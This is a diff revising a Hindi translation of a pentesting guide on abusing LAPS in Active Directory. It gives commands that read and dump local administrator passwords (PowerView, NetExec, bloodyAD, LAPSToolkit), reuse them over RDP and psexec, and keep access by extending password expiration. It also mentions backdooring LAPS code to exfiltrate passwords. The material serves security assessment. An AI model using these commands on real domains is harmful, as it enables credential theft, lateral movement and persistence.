@@ -3,38 +3,41 @@
 {{#include ../../banners/hacktricks-training.md}}
 
 
-## <span class="translation-source-anchor" id="basic-information"></span>बुनियादी जानकारी
+## <span class="translation-source-anchor" id="basic-information"></span>मूल जानकारी
 
-किसी assessment के दौरान आपको वर्तमान में **2 LAPS flavours** मिल सकते हैं:
+मूल्यांकन के दौरान आपको वर्तमान में **2 LAPS प्रकार** मिल सकते हैं:
 
-- **Legacy Microsoft LAPS**: local administrator password को **`ms-Mcs-AdmPwd`** में और expiration time को **`ms-Mcs-AdmPwdExpirationTime`** में store करता है।
-- **Windows LAPS** (April 2023 updates के बाद से Windows में built-in): अभी भी legacy mode को emulate कर सकता है, लेकिन native mode में यह **`msLAPS-*`** attributes का उपयोग करता है और **password encryption**, **password history** तथा domain controllers के लिए **DSRM password backup** support करता है।
+- **लेगेसी Microsoft LAPS**: स्थानीय व्यवस्थापक पासवर्ड को **`ms-Mcs-AdmPwd`** में और समाप्ति समय को **`ms-Mcs-AdmPwdExpirationTime`** में संग्रहीत करता है।
+- **Windows LAPS** (अप्रैल 2023 के अपडेट से Windows में अंतर्निहित): अब भी लेगेसी मोड का अनुकरण कर सकता है, लेकिन नेटिव मोड में यह **`msLAPS-*`** विशेषताओं का उपयोग करता है, और **पासवर्ड एन्क्रिप्शन**, **पासवर्ड इतिहास**, और डोमेन नियंत्रकों के लिए **DSRM पासवर्ड बैकअप** का समर्थन करता है।
 
-LAPS को **local administrator passwords** manage करने के लिए design किया गया है, जिससे domain-joined computers पर ये passwords **unique, randomized और frequently changed** रहते हैं। यदि आप उन attributes को read कर सकते हैं, तो आमतौर पर affected host पर **local admin के रूप में pivot** कर सकते हैं। कई environments में महत्वपूर्ण बात केवल password को read करना नहीं है, बल्कि यह पता लगाना भी है कि password attributes तक access **किसे delegated किया गया है**।
+LAPS को **स्थानीय व्यवस्थापक पासवर्ड** प्रबंधित करने के लिए डिज़ाइन किया गया है, जिससे वे डोमेन से जुड़े कंप्यूटरों पर **अद्वितीय, यादृच्छिक और बार-बार बदले जाने वाले** रहते हैं। यदि आप इन विशेषताओं को पढ़ सकते हैं, तो आम तौर पर आप प्रभावित होस्ट पर **स्थानीय व्यवस्थापक के रूप में प्रवेश कर सकते हैं**। कई परिवेशों में, दिलचस्प बात केवल पासवर्ड पढ़ना ही नहीं, बल्कि यह पता लगाना भी है कि पासवर्ड विशेषताओं तक पहुंच **किन लोगों को सौंपी गई थी**।
 
-### Legacy Microsoft LAPS attributes
+### <span class="translation-source-anchor" id="legacy-microsoft-laps-attributes"></span>लेगेसी Microsoft LAPS विशेषताएँ
 
-Domain के computer objects में, Legacy Microsoft LAPS implementation के कारण दो attributes जुड़ जाते हैं:<sup>[[1]](#references)</sup>
+डोमेन के कंप्यूटर ऑब्जेक्ट में, लेगेसी Microsoft LAPS के कार्यान्वयन से दो विशेषताएँ जुड़ती हैं:<sup>[[1]](#references)</sup>
 
-- **`ms-Mcs-AdmPwd`**: **plain-text administrator password**
-- **`ms-Mcs-AdmPwdExpirationTime`**: **password expiration time**
+- **`ms-Mcs-AdmPwd`**: **सादा-पाठ व्यवस्थापक पासवर्ड**
+- **`ms-Mcs-AdmPwdExpirationTime`**: **पासवर्ड समाप्ति समय**
 
-### Windows LAPS attributes
+### <span class="translation-source-anchor" id="windows-laps-attributes"></span>Windows LAPS विशेषताएँ
 
-Native Windows LAPS computer objects में कई नए attributes जोड़ता है:<sup>[[2]](#references)</sup>
+नेटिव Windows LAPS कंप्यूटर ऑब्जेक्ट में कई नई विशेषताएँ जोड़ता है:<sup>[[2]](#references)</sup>
 
-- **`msLAPS-Password`**: encryption enabled न होने पर JSON के रूप में stored clear-text password blob
-- **`msLAPS-PasswordExpirationTime`**: scheduled expiration time
-- **`msLAPS-EncryptedPassword`**: encrypted current password
-- **`msLAPS-EncryptedPasswordHistory`**: encrypted password history
-- **`msLAPS-EncryptedDSRMPassword`** / **`msLAPS-EncryptedDSRMPasswordHistory`**: domain controllers के लिए encrypted DSRM password data
-- **`msLAPS-CurrentPasswordVersion`**: Windows Server 2025 forest schema में newer rollback-detection logic द्वारा उपयोग की जाने वाली GUID-based version tracking
+- **`msLAPS-Password`**: एन्क्रिप्शन सक्षम न होने पर JSON के रूप में संग्रहीत स्पष्ट-पाठ पासवर्ड ब्लॉब
+- **`msLAPS-PasswordExpirationTime`**: निर्धारित समाप्ति समय
+- **`msLAPS-EncryptedPassword`**: एन्क्रिप्ट किया गया वर्तमान पासवर्ड
+- **`msLAPS-EncryptedPasswordHistory`**: एन्क्रिप्ट किया गया पासवर्ड इतिहास
+- **`msLAPS-EncryptedDSRMPassword`** / **`msLAPS-EncryptedDSRMPasswordHistory`**: डोमेन नियंत्रकों के लिए एन्क्रिप्ट किया गया DSRM पासवर्ड डेटा
+- **`msLAPS-CurrentPasswordVersion`**: GUID-आधारित संस्करण ट्रैकिंग, जिसका उपयोग नए रोलबैक-पहचान तर्क द्वारा किया जाता है (Windows Server 2025 फ़ॉरेस्ट स्कीमा)
 
-जब **`msLAPS-Password`** readable होता है, तो value एक JSON object होती है जिसमें account name, update time और clear-text password शामिल होते हैं, उदाहरण के लिए:<sup>[[2]](#references)</sup>
+जब **`msLAPS-Password`** पढ़ा जा सकता है, तो इसका मान एक JSON ऑब्जेक्ट होता है, जिसमें खाता नाम, अपडेट समय और स्पष्ट-पाठ पासवर्ड शामिल होते हैं, उदाहरण के लिए:<sup>[[2]](#references)</sup>
+
 ```json
 {"n":"Administrator","t":"1d8161b41c41cde","p":"A6a3#7%..."}
 ```
-### जाँचें कि सक्रिय है_EDEFAULT
+
+### <span class="translation-source-anchor" id="check-if-activated"></span>जाँचें कि क्या सक्रिय है
+
 ```bash
 # Legacy Microsoft LAPS policy
 reg query "HKLM\Software\Policies\Microsoft Services\AdmPwd" /v AdmPwdEnabled
@@ -51,20 +54,22 @@ Get-DomainGPO | ? { $_.DisplayName -like "*laps*" } | select DisplayName, Name, 
 
 # Legacy Microsoft LAPS-enabled computers (any Domain User can usually read the expiration attribute)
 Get-DomainObject -SearchBase "LDAP://DC=sub,DC=domain,DC=local" |
-? { $_."ms-mcs-admpwdexpirationtime" -ne $null } |
-select DnsHostname
+  ? { $_."ms-mcs-admpwdexpirationtime" -ne $null } |
+  select DnsHostname
 
 # Native Windows LAPS-enabled computers
 Get-DomainObject -LDAPFilter '(|(msLAPS-PasswordExpirationTime=*)(msLAPS-EncryptedPassword=*)(msLAPS-Password=*))' |
-select DnsHostname
+  select DnsHostname
 ```
-## LAPS Password Access
 
-आप `\\dc\SysVol\domain\Policies\{4A8A4E8E-929F-401A-95BD-A7D40E0976C8}\Machine\Registry.pol` से **raw LAPS policy** को **download** कर सकते हैं और फिर इस file को human-readable format में बदलने के लिए [**GPRegistryPolicyParser**](https://github.com/PowerShell/GPRegistryPolicyParser) package से **`Parse-PolFile`** का उपयोग कर सकते हैं।
+## <span class="translation-source-anchor" id="laps-password-access"></span>LAPS पासवर्ड तक पहुंच
 
-### Legacy Microsoft LAPS PowerShell cmdlets
+आप **कच्ची LAPS नीति डाउनलोड** `\\dc\SysVol\domain\Policies\{4A8A4E8E-929F-401A-95BD-A7D40E0976C8}\Machine\Registry.pol` से कर सकते हैं और फिर **`Parse-PolFile`** का उपयोग [**GPRegistryPolicyParser**](https://github.com/PowerShell/GPRegistryPolicyParser) पैकेज से इसे इस्तेमाल करके इस फ़ाइल को मानव-पठनीय फ़ॉर्मेट में बदल सकते हैं।
 
-यदि legacy LAPS module installed है, तो निम्नलिखित cmdlets आमतौर पर उपलब्ध होते हैं:
+### <span class="translation-source-anchor" id="legacy-microsoft-laps-powershell-cmdlets"></span>पुराने Microsoft LAPS PowerShell cmdlets
+
+यदि पुराना LAPS मॉड्यूल इंस्टॉल है, तो आमतौर पर निम्नलिखित cmdlets उपलब्ध होते हैं:
+
 ```bash
 Get-Command *AdmPwd*
 
@@ -85,9 +90,11 @@ Find-AdmPwdExtendedRights -Identity Workstations | fl
 # Read the password
 Get-AdmPwdPassword -ComputerName wkstn-2 | fl
 ```
-### Windows LAPS PowerShell cmdlets
 
-Native Windows LAPS एक नए PowerShell module और नए cmdlets के साथ आता है:
+### <span class="translation-source-anchor" id="windows-laps-powershell-cmdlets"></span>Windows LAPS PowerShell कमांडलेट
+
+Windows LAPS में मूल रूप से एक नया PowerShell मॉड्यूल और नए cmdlets शामिल हैं:
+
 ```bash
 Get-Command *Laps*
 
@@ -107,19 +114,21 @@ Get-LapsADPassword -Identity dc01.contoso.local -AsPlainText
 $cred = Get-Credential CONTOSO\LAPSDecryptor
 Get-LapsADPassword -Identity wkstn-2 -AsPlainText -DecryptionCredential $cred
 ```
-यहां कुछ operational details महत्वपूर्ण हैं:<sup>[[3]](#references)</sup>
 
-- **`Get-LapsADPassword`** अपने-आप **legacy LAPS**, **clear-text Windows LAPS**, और **encrypted Windows LAPS** को handle करता है।
-- यदि password encrypted है और आप उसे **read** कर सकते हैं, लेकिन **decrypt** नहीं कर सकते, तो cmdlet **`Source`**, **`DecryptionStatus`**, और **`AuthorizedDecryptor`** जैसे metadata लौटाता है, भले ही वह clear-text password न लौटा सके।
-- **encrypted Windows LAPS** में **read permission** और **decrypt permission** **अलग controls** हैं। OU / object पर read access होने का यह अर्थ अपने-आप नहीं है कि आप **`msLAPS-EncryptedPassword`** को decrypt कर सकते हैं।
-- **Password history** केवल तब उपलब्ध होती है जब **Windows LAPS encryption** enabled हो।
-- Domain controllers पर, लौटाया गया source **`EncryptedDSRMPassword`** हो सकता है।
+यहाँ कुछ परिचालन संबंधी विवरण महत्वपूर्ण हैं:<sup>[[3]](#references)</sup>
 
-Assessment के दौरान यह उपयोगी है, क्योंकि **`AuthorizedDecryptor`** field बताती है कि blob किस user या group के लिए encrypted था। इससे अक्सर failed password read को privilege-escalation के नए target में बदला जा सकता है।
+- **`Get-LapsADPassword`** स्वचालित रूप से **पुराने LAPS**, **सादे टेक्स्ट वाले Windows LAPS**, और **एन्क्रिप्टेड Windows LAPS** को संभालता है।
+- यदि पासवर्ड एन्क्रिप्टेड है और आप उसे **पढ़** सकते हैं, लेकिन **डिक्रिप्ट** नहीं कर सकते, तो cmdlet **`Source`**, **`DecryptionStatus`** जैसी मेटाडेटा लौटाता है, और **`AuthorizedDecryptor`** भी, भले ही वह सादा टेक्स्ट पासवर्ड न लौटा सके।
+- **एन्क्रिप्टेड Windows LAPS** में, **पढ़ने की अनुमति** और **डिक्रिप्ट करने की अनुमति** **अलग-अलग नियंत्रण** हैं। OU / ऑब्जेक्ट तक पढ़ने की पहुँच होने का यह मतलब अपने-आप नहीं है कि आप **`msLAPS-EncryptedPassword`** को डिक्रिप्ट कर सकते हैं।
+- **पासवर्ड इतिहास** केवल तभी उपलब्ध होता है जब **Windows LAPS एन्क्रिप्शन** सक्षम हो।
+- डोमेन कंट्रोलर पर, लौटाया गया स्रोत **`EncryptedDSRMPassword`** हो सकता है।
+
+आकलन के दौरान यह उपयोगी होता है, क्योंकि **`AuthorizedDecryptor`** फ़ील्ड बताता है कि ब्लॉब को **किस उपयोगकर्ता या समूह के लिए एन्क्रिप्ट किया गया था**; इससे अक्सर पासवर्ड पढ़ने में विफलता विशेषाधिकार-वृद्धि के नए लक्ष्य की ओर ले जाती है।
 
 ### PowerView / LDAP
 
-**PowerView** का उपयोग यह पता लगाने और password read करने के लिए भी किया जा सकता है कि password को कौन read कर सकता है:
+यह पता लगाने के लिए **PowerView** का भी उपयोग किया जा सकता है कि **कौन पासवर्ड पढ़ सकता है और उसे पढ़ सकता है**:
+
 ```bash
 # Legacy Microsoft LAPS: find principals with rights over the OU
 Find-AdmPwdExtendedRights -Identity Workstations | fl
@@ -130,18 +139,22 @@ Get-DomainObject -Identity wkstn-2 -Properties ms-Mcs-AdmPwd,ms-Mcs-AdmPwdExpira
 # Native Windows LAPS clear-text mode
 Get-DomainObject -Identity wkstn-2 -Properties msLAPS-Password,msLAPS-PasswordExpirationTime
 ```
-यदि **`msLAPS-Password`** readable है, तो लौटाए गए JSON को parse करें और password के लिए **`p`** तथा managed local admin account name के लिए **`n`** निकालें।
+
+यदि **`msLAPS-Password`** पढ़ा जा सकता है, तो लौटाए गए JSON को पार्स करें और पासवर्ड के लिए **`p`** तथा प्रबंधित स्थानीय एडमिन खाते के नाम के लिए **`n`** निकालें।
+
 ```bash
 # Extract both the password and the real managed account name
 $laps = (Get-DomainObject -Identity wkstn-2 -Properties msLAPS-Password)."msLAPS-Password" | ConvertFrom-Json
 $laps.n
 $laps.p
 ```
-वह **`n`** field नए deployments में महत्वपूर्ण है क्योंकि **Windows LAPS automatic account management** built-in **`Administrator`** के बजाय **custom account** को target कर सकता है, और नए **Windows 11 24H2 / Windows Server 2025** systems उस account name को **randomize** भी कर सकते हैं।<sup>[[4]](#references)</sup>
 
-### Linux / remote tooling
+यह **`n`** फ़ील्ड नए डिप्लॉयमेंट में महत्वपूर्ण है, क्योंकि **Windows LAPS का स्वचालित खाता प्रबंधन** , अंतर्निहित **`Administrator`** के बजाय **कस्टम खाते** को लक्षित कर सकता है, और नए **Windows 11 24H2 / Windows Server 2025** सिस्टम उस खाते का नाम **रैंडम** भी कर सकते हैं।<sup>[[4]](#references)</sup>
 
-Modern tooling legacy Microsoft LAPS और Windows LAPS दोनों को support करता है.
+### <span class="translation-source-anchor" id="linux--remote-tooling"></span>Linux / रिमोट टूलिंग
+
+आधुनिक टूलिंग पुराने Microsoft LAPS और Windows LAPS, दोनों का समर्थन करती है।
+
 ```bash
 # NetExec / CrackMapExec lineage: dump LAPS values over LDAP
 nxc ldap 10.10.10.10 -u user -p password -M laps
@@ -157,28 +170,30 @@ nxc smb 10.10.10.0/24 -u user-can-read-laps -p 'Passw0rd!' --laps customadmin
 
 # Legacy Microsoft LAPS with bloodyAD
 bloodyAD --host 10.10.10.10 -d contoso.local -u user -p 'Passw0rd!' \
-get search --filter '(ms-mcs-admpwdexpirationtime=*)' \
---attr ms-mcs-admpwd,ms-mcs-admpwdexpirationtime
+  get search --filter '(ms-mcs-admpwdexpirationtime=*)' \
+  --attr ms-mcs-admpwd,ms-mcs-admpwdexpirationtime
 ```
+
 Notes:
 
-- हाल के **NetExec** builds **`ms-Mcs-AdmPwd`**, **`msLAPS-Password`**, और **`msLAPS-EncryptedPassword`** को support करते हैं।
-- **`pyLAPS`** Linux से **legacy Microsoft LAPS** के लिए अभी भी उपयोगी है, लेकिन यह केवल **`ms-Mcs-AdmPwd`** को target करता है।
-- नए cross-platform tooling जैसे **`LAPS4LINUX`**, **`dpapi-ng`**-based tooling, और हाल के **NetExec** workflows non-Windows hosts से **native Windows LAPS** को भी handle कर सकते हैं।
-- यदि environment **encrypted Windows LAPS** का उपयोग करता है, तो एक simple LDAP read पर्याप्त नहीं है; आपको **authorized decryptor** (या equivalent decryption material, जैसे offline domain DPAPI-NG root key material) भी होना चाहिए।<sup>[[5]](#references)</sup>
-- **Windows 11 24H2 / Windows Server 2025** पर यह assume न करें कि managed local admin हमेशा **`Administrator`** ही होगा। Automatic account management एक custom account बना सकता है और optionally उसका name randomize कर सकता है, इसलिए scale पर **`--laps`** का उपयोग करने से पहले **`n`** / **`Account`** के माध्यम से account name discover करें।<sup>[[4]](#references)</sup>
+- NetExec के नए **NetExec** बिल्ड **`ms-Mcs-AdmPwd`**, **`msLAPS-Password`**, और **`msLAPS-EncryptedPassword`** का समर्थन करते हैं।
+- Linux से **`pyLAPS`** अब भी **पुराने Microsoft LAPS** के लिए उपयोगी है, लेकिन यह केवल **`ms-Mcs-AdmPwd`** को लक्षित करता है।
+- **`LAPS4LINUX`**, **`dpapi-ng`**-आधारित टूलिंग और हाल के **NetExec** वर्कफ़्लो जैसे नए क्रॉस-प्लेटफ़ॉर्म टूल, गैर-Windows होस्ट से भी **नेटिव Windows LAPS** को संभाल सकते हैं।
+- यदि परिवेश **एन्क्रिप्टेड Windows LAPS** का उपयोग करता है, तो केवल LDAP रीड पर्याप्त नहीं है; आपको **अधिकृत डिक्रिप्टर** (या समकक्ष डिक्रिप्शन सामग्री, जैसे ऑफ़लाइन डोमेन DPAPI-NG रूट की सामग्री) भी होना चाहिए।<sup>[[5]](#references)</sup>
+- **Windows 11 24H2 / Windows Server 2025** पर, यह न मानें कि प्रबंधित लोकल एडमिन हमेशा **`Administrator`** ही होगा। स्वचालित खाता प्रबंधन एक कस्टम खाता बना सकता है और वैकल्पिक रूप से उसका नाम रैंडमाइज़ कर सकता है, इसलिए बड़े पैमाने पर **`--laps`** का उपयोग करने से पहले **`n`** / **`Account`** के ज़रिए खाते का नाम पता करें।<sup>[[4]](#references)</sup>
 
-### Directory synchronization abuse
+### <span class="translation-source-anchor" id="directory-synchronization-abuse"></span>डायरेक्टरी सिंक्रनाइज़ेशन का दुरुपयोग
 
-यदि आपके पास प्रत्येक computer object पर direct read access के बजाय domain-level **directory synchronization** rights हैं, तो भी LAPS interesting हो सकता है।
+यदि आपके पास हर कंप्यूटर ऑब्जेक्ट पर सीधे पढ़ने की पहुँच के बजाय डोमेन-स्तर के **डायरेक्टरी सिंक्रनाइज़ेशन** अधिकार हैं, तो भी LAPS उपयोगी हो सकता है।
 
-**`DS-Replication-Get-Changes`** को **`DS-Replication-Get-Changes-In-Filtered-Set`** या **`DS-Replication-Get-Changes-All`** के साथ combine करके legacy **`ms-Mcs-AdmPwd`** जैसे **confidential / RODC-filtered** attributes को synchronize किया जा सकता है। BloodHound इसे **`SyncLAPSPassword`** के रूप में model करता है। Replication-rights background के लिए [DCSync](dcsync.md) देखें।
+**`DS-Replication-Get-Changes`** के साथ **`DS-Replication-Get-Changes-In-Filtered-Set`** या **`DS-Replication-Get-Changes-All`** के संयोजन का उपयोग सिंक्रनाइज़ करने के लिए किया जा सकता है **गोपनीय / RODC-फ़िल्टर किए गए** एट्रिब्यूट, जैसे पुराना **`ms-Mcs-AdmPwd`**। BloodHound इसे **`SyncLAPSPassword`** के रूप में मॉडल करता है। प्रतिकृति-अधिकारों की पृष्ठभूमि के लिए [DCSync](dcsync.md) देखें।
 
 ## LAPSToolkit
 
-[LAPSToolkit](https://github.com/leoloobeek/LAPSToolkit) कई functions के साथ LAPS enumeration को facilitate करता है।<sup>[[6]](#references)</sup>\
-इनमें से एक **LAPS enabled सभी computers** के लिए **`ExtendedRights`** को parse करना है। यह विशेष रूप से उन **groups** को दिखाता है जिन्हें **LAPS passwords read करने के लिए delegated** किया गया है; इनमें अक्सर protected groups के users होते हैं।\
-जो **account** किसी **computer** को domain से **join** करता है, उसे उस host पर `All Extended Rights` प्राप्त होते हैं, और यह right उस **account** को **passwords read** करने की ability देता है। Enumeration से ऐसा user account दिखाई दे सकता है जो किसी host पर LAPS password read कर सकता है। इससे हम ऐसे **specific AD users** को **target** करने में सहायता प्राप्त कर सकते हैं जो LAPS passwords read कर सकते हैं।
+[LAPSToolkit](https://github.com/leoloobeek/LAPSToolkit) कई फ़ंक्शन्स के ज़रिए LAPS की गणना को आसान बनाता है।<sup>[[6]](#references)</sup>\
+इनमें से एक है **`ExtendedRights`** को पार्स करके **LAPS सक्षम सभी कंप्यूटरों** का पता लगाना। इससे उन **समूहों** का खास तौर पर पता चलता है जिन्हें **LAPS पासवर्ड पढ़ने का अधिकार सौंपा गया है**; इनमें अक्सर संरक्षित समूहों के उपयोगकर्ता होते हैं।\
+डोमेन से **कंप्यूटर जोड़ने** वाले **खाते** को उस होस्ट पर `All Extended Rights` मिलते हैं, और यह अधिकार उस **खाते** को **पासवर्ड पढ़ने** की क्षमता देता है। गणना से ऐसा उपयोगकर्ता खाता सामने आ सकता है जो किसी होस्ट पर LAPS पासवर्ड पढ़ सकता है। इससे हमें ऐसे **विशिष्ट AD उपयोगकर्ताओं को निशाना बनाने** में मदद मिल सकती है जो LAPS पासवर्ड पढ़ सकते हैं।
+
 ```bash
 # Get groups that can read passwords
 Find-LAPSDelegatedGroups
@@ -202,9 +217,11 @@ ComputerName                Password       Expiration
 ------------                --------       ----------
 DC01.DOMAIN_NAME.LOCAL      j&gR+A(s976Rf% 12/10/2022 13:24:41
 ```
-## NetExec / CrackMapExec से LAPS Passwords Dump करना
 
-यदि आपके पास interactive PowerShell नहीं है, तो आप LDAP के माध्यम से इस privilege का remotely abuse कर सकते हैं:
+## <span class="translation-source-anchor" id="dumping-laps-passwords-with-netexec--crackmapexec"></span>NetExec / CrackMapExec से LAPS पासवर्ड डंप करना
+
+यदि आपके पास इंटरैक्टिव PowerShell नहीं है, तो LDAP के ज़रिए दूरस्थ रूप से इस विशेषाधिकार का दुरुपयोग कर सकते हैं:
+
 ```bash
 # Legacy syntax still widely seen in writeups
 crackmapexec ldap 10.10.10.10 -u user -p password --kdcHost 10.10.10.10 -M laps
@@ -212,9 +229,11 @@ crackmapexec ldap 10.10.10.10 -u user -p password --kdcHost 10.10.10.10 -M laps
 # Current project name / syntax
 nxc ldap 10.10.10.10 -u user -p password -M laps
 ```
-यह उन सभी LAPS secrets को dump करता है जिन्हें user पढ़ सकता है, जिससे आप अलग local administrator password का उपयोग करके lateral movement कर सकते हैं।
 
-## LAPS Password का उपयोग करना
+यह उन सभी LAPS सीक्रेट्स को डंप करता है जिन्हें उपयोगकर्ता पढ़ सकता है, जिससे आप किसी दूसरे लोकल एडमिनिस्ट्रेटर पासवर्ड के साथ नेटवर्क में आगे बढ़ सकते हैं।
+
+## <span class="translation-source-anchor" id="using-laps-password"></span>LAPS पासवर्ड का उपयोग
+
 ```bash
 xfreerdp /v:192.168.1.1:3389 /u:Administrator
 Password: 2Z@Ae)7!{9#Cq
@@ -222,13 +241,15 @@ Password: 2Z@Ae)7!{9#Cq
 python psexec.py Administrator@web.example.com
 Password: 2Z@Ae)7!{9#Cq
 ```
-## LAPS Persistence
 
-### Expiration Date
+## <span class="translation-source-anchor" id="laps-persistence"></span>LAPS दृढ़ता
 
-एक बार admin बनने के बाद, **passwords प्राप्त करना** और **expiration date को भविष्य में सेट करके** किसी machine को अपना **password अपडेट करने से रोकना** संभव है।
+### <span class="translation-source-anchor" id="expiration-date"></span>समाप्ति तिथि
 
-Legacy Microsoft LAPS:
+एडमिन बनने के बाद, **पासवर्ड प्राप्त करना** और **समाप्ति तिथि को भविष्य में सेट करके** किसी मशीन को अपना **पासवर्ड** **अपडेट करने से** **रोकना** संभव है।
+
+पुराना Microsoft LAPS:
+
 ```bash
 # Get expiration time
 Get-DomainObject -Identity computer-21 -Properties ms-mcs-admpwdexpirationtime
@@ -237,7 +258,9 @@ Get-DomainObject -Identity computer-21 -Properties ms-mcs-admpwdexpirationtime
 ## SYSTEM on the computer is needed
 Set-DomainObject -Identity wkstn-2 -Set @{"ms-mcs-admpwdexpirationtime"="232609935231523081"}
 ```
-Native Windows LAPS इसके बजाय **`msLAPS-PasswordExpirationTime`** का उपयोग करता है:
+
+नेटिव Windows LAPS इसके बजाय **`msLAPS-PasswordExpirationTime`** का उपयोग करता है:
+
 ```bash
 # Read the current expiration timestamp
 Get-DomainObject -Identity wkstn-2 -Properties msLAPS-PasswordExpirationTime
@@ -245,24 +268,26 @@ Get-DomainObject -Identity wkstn-2 -Properties msLAPS-PasswordExpirationTime
 # Push the expiration into the future
 Set-DomainObject -Identity wkstn-2 -Set @{"msLAPS-PasswordExpirationTime"="133801632000000000"}
 ```
+
 > [!WARNING]
-> यदि कोई **admin** **`Reset-AdmPwdPassword`** / **`Reset-LapsPassword`** का उपयोग करता है, या **Do not allow password expiration time longer than required by policy** सक्षम है, तो password फिर भी rotate होगा।
+> यदि कोई **व्यवस्थापक** **`Reset-AdmPwdPassword`** / **`Reset-LapsPassword`** का उपयोग करता है, तो पासवर्ड फिर भी बदल जाएगा, या यदि **नीति के अनुसार आवश्यक अवधि से अधिक समय तक पासवर्ड की समाप्ति को अनुमति न दें** सक्षम है।
 
-### नए Windows LAPS पर snapshot rollback संबंधी सावधानी
+### <span class="translation-source-anchor" id="snapshot-rollback-caveat-on-newer-windows-laps"></span>नए Windows LAPS में स्नैपशॉट रोलबैक की चेतावनी
 
-पुराने snapshot / image rollback tricks हाल के **Windows LAPS** deployments के विरुद्ध **कम विश्वसनीय** हैं। **Windows 11 24H2 / Windows Server 2025** पर, यदि forest schema में **`msLAPS-CurrentPasswordVersion`** (**Windows Server 2025 forest schema**) शामिल है, तो client स्थानीय रूप से cached GUID की तुलना AD में stored value से करता है और rollback के कारण **torn state** बनने पर **तुरंत password rotate** कर देता है।
+पुरानी स्नैपशॉट / इमेज रोलबैक तरकीबें हाल के **Windows LAPS** परिनियोजनों के विरुद्ध **कम भरोसेमंद** हैं। **Windows 11 24H2 / Windows Server 2025** पर, यदि फ़ॉरेस्ट स्कीमा में **`msLAPS-CurrentPasswordVersion`** (**Windows Server 2025 फ़ॉरेस्ट स्कीमा**) शामिल है, तो क्लाइंट स्थानीय रूप से कैश किए गए GUID की तुलना AD में संग्रहीत मान से करता है और रोलबैक से **असंगत स्थिति** बनने पर **पासवर्ड तुरंत बदल देता है**।
 
-व्यवहार में, इसका अर्थ है कि snapshot-based persistence या किसी पुराने ज्ञात local admin password को पुनर्जीवित करने के प्रयास जल्दी निष्फल हो सकते हैं, बजाय इसके कि वे अगले सामान्य expiration तक बने रहें।<sup>[[2]](#references)</sup>
+व्यवहार में, इसका अर्थ है कि स्नैपशॉट-आधारित स्थायित्व या पुराने ज्ञात स्थानीय व्यवस्थापक पासवर्ड को फिर से सक्रिय करने के प्रयास जल्दी निष्फल हो सकते हैं, और अगले सामान्य समाप्ति समय तक नहीं टिकेंगे।<sup>[[2]](#references)</sup>
 
-यह protection केवल **AD-backed Windows LAPS** पर लागू होती है और यह भी आवश्यक है कि reverted machine **AD से दोबारा authenticate** कर सके। यदि machine अब AD से communicate नहीं कर सकती, तो **password history** या **AD backup access** अभी भी मदद कर सकते हैं।
+यह सुरक्षा केवल **AD-समर्थित Windows LAPS** पर लागू होती है और फिर भी इस पर निर्भर करती है कि वापस लौटाई गई मशीन **AD से दोबारा प्रमाणित** हो सके। यदि मशीन अब AD से संपर्क नहीं कर सकती, तो **पासवर्ड इतिहास** या **AD बैकअप तक पहुँच** शायद अब भी काम आ सकती है।
 
-### Automatic account management tamper संबंधी सावधानी
+### <span class="translation-source-anchor" id="automatic-account-management-tamper-caveat"></span>स्वचालित खाता प्रबंधन में छेड़छाड़ की चेतावनी
 
-जब **automatic account management** सक्षम होता है, तो Windows LAPS managed local admin account के lifecycle का नियंत्रण रखता है। उस account का नाम बदलने, उसे reconfigure करने या किसी अन्य प्रकार से tamper करने के अप्रत्याशित प्रयास **`STATUS_POLICY_CONTROLLED_ACCOUNT`** / **`ERROR_POLICY_CONTROLLED_ACCOUNT`** के साथ reject किए जा सकते हैं। इसलिए managed LAPS account को चुपचाप modify करने पर निर्भर persistence नए endpoints पर कम विश्वसनीय है।<sup>[[4]](#references)</sup>
+जब **स्वचालित खाता प्रबंधन** सक्षम होता है, तो Windows LAPS प्रबंधित स्थानीय व्यवस्थापक खाते के जीवनचक्र का स्वामी होता है। उस खाते का नाम बदलने, पुनः कॉन्फ़िगर करने या अन्यथा उसमें छेड़छाड़ करने के अप्रत्याशित प्रयासों को **`STATUS_POLICY_CONTROLLED_ACCOUNT`** / **`ERROR_POLICY_CONTROLLED_ACCOUNT`** के साथ अस्वीकार किया जा सकता है, इसलिए प्रबंधित LAPS खाते को चुपचाप संशोधित करने पर निर्भर स्थायित्व नए एंडपॉइंट पर कम भरोसेमंद है।<sup>[[4]](#references)</sup>
 
-### AD backups से historical passwords recover करना
+### <span class="translation-source-anchor" id="recovering-historical-passwords-from-ad-backups"></span>AD बैकअप से पुराने पासवर्ड पुनर्प्राप्त करना
 
-जब **Windows LAPS encryption + password history** सक्षम हो, तो mounted AD backups secrets का एक अतिरिक्त source बन सकते हैं। यदि आप mounted AD snapshot access कर सकते हैं और **recovery mode** का उपयोग कर सकते हैं, तो live DC से communicate किए बिना पुराने stored passwords query कर सकते हैं।<sup>[[3]](#references)</sup>
+जब **Windows LAPS एन्क्रिप्शन + पासवर्ड इतिहास** सक्षम होता है, तो माउंट किए गए AD बैकअप रहस्यों का एक अतिरिक्त स्रोत बन सकते हैं। यदि आप माउंट किए गए AD स्नैपशॉट तक पहुँच सकते हैं और **पुनर्प्राप्ति मोड** का उपयोग कर सकते हैं, तो लाइव DC से संपर्क किए बिना पुराने संग्रहीत पासवर्ड पूछ सकते हैं।<sup>[[3]](#references)</sup>
+
 ```bash
 # Query a mounted AD snapshot on port 50000
 Get-LapsADPassword -Identity wkstn-2 -AsPlainText -Port 50000 -RecoveryMode
@@ -270,21 +295,22 @@ Get-LapsADPassword -Identity wkstn-2 -AsPlainText -Port 50000 -RecoveryMode
 # Historical entries if history is enabled
 Get-LapsADPassword -Identity wkstn-2 -AsPlainText -IncludeHistory -Port 50000 -RecoveryMode
 ```
-यह मुख्य रूप से **AD backup theft**, **offline forensics abuse**, या **disaster-recovery media access** के दौरान प्रासंगिक है।
 
-### Backdoor
+यह मुख्य रूप से **AD बैकअप की चोरी**, **ऑफ़लाइन फ़ोरेंसिक के दुरुपयोग** या **आपदा-पुनर्प्राप्ति मीडिया तक पहुँच** के दौरान प्रासंगिक है।
 
-legacy Microsoft LAPS का original source code [यहाँ](https://github.com/GreyCorbel/admpwd) पाया जा सकता है, इसलिए code में एक backdoor डालना संभव है (उदाहरण के लिए `Main/AdmPwd.PS/Main.cs` में `Get-AdmPwdPassword` method के अंदर), जो किसी तरह **नए passwords को exfiltrate करे या उन्हें कहीं store करे**।
+### <span class="translation-source-anchor" id="backdoor"></span>बैकडोर
 
